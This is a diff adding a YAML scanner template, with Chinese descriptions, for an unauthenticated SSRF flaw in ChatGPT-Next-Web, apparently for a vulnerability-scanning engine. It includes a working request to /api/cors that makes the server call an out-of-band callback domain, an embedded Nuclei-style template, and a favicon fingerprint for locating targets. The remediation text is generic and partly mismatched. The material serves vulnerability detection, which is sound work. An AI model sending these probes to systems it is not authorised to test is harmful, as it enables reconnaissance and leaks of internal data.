@@ -1,0 +1,103 @@
+Id:
+VulnIde: 'vuln-Tss-0783-2'
+Name: 'ChatGPT-Next-Web SSRF漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/api/cors/http:%2f%2f$oobDomain%23'
+    Headers: |-
+      matchers: 
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: ''
+    OobWaitMs: 10000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: 'CWE-74'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】0x01 漏洞描述
+
+  ChatGPT Next Web 存在SSRF漏洞,未经身份验证的攻击者可利用此漏洞构造恶意请求获取系统内部敏感信息及配置文件，造成信息泄露。
+
+  0x02 漏洞环境
+
+  Quake语法：favicon: "3cb541d6e3e1233ad096da9d0c950765"
+
+
+
+
+
+  0x03 漏洞复现
+
+
+
+
+
+  0x04 漏洞修复建议
+
+  升级至安全版本
+
+  0x05 工具
+
+
+  id: Chatgpt-SSRF
+
+  info:
+  name: ChatGPT-Next-Web 存在SSRF漏洞,未经身份验证的攻击者可利用此漏洞构造恶意请求获取系统内部敏感信息及配置文件，造成信息泄露。
+  author: 
+  severity: high
+  variables:
+  filename: "{{to_lower(rand_base(10))}}"
+  boundary: "{{to_lower(rand_base(20))}}"
+  http:
+  - raw:
+  - |
+  GET /api/cors/http:%2f%2f{{interactsh-url}}%23 HTTP/1.1
+  Host:{{Hostname}}
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+  Content-Length: 0
+
+  matchers:
+  - type: dsl
+  dsl:
+  - contains(interactsh_protocol, "dns")
+  condition: and
+
+
+
+
+
+  漏洞利用工具，工具可在设置上配置Ceye，当然也可以不设置，如果不设置将会使用我内置的Ceye
+
+
+
+
+
+
+
+
+
+  
+  【判定依据（反连 OOB）】payload 里的反连域名已替换为引擎变量 `$oobDomain`，只要目标真的发起了外连，反连平台就会留下 DNS 命中——这是代码/命令真的执行了的硬证据，不需要回显。
+  【使用前提】任务里必须配置了反连平台；未配置时 `$oobDomain` 为空串，payload 里的域名会变成空域名（无害），本模版判否。
+  【原语料域名】语料使用占位域名（已替换）
+  【语料来源】xsssql（xsssql/aid-14540）
+Solution: |-
+  禁止把不可信输入交给代码/命令/表达式执行（反序列化、OGNL/SpEL、JNDI 等）；升级受影响组件；在出口侧限制服务器主动外连（可显著降低此类漏洞的可利用性）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
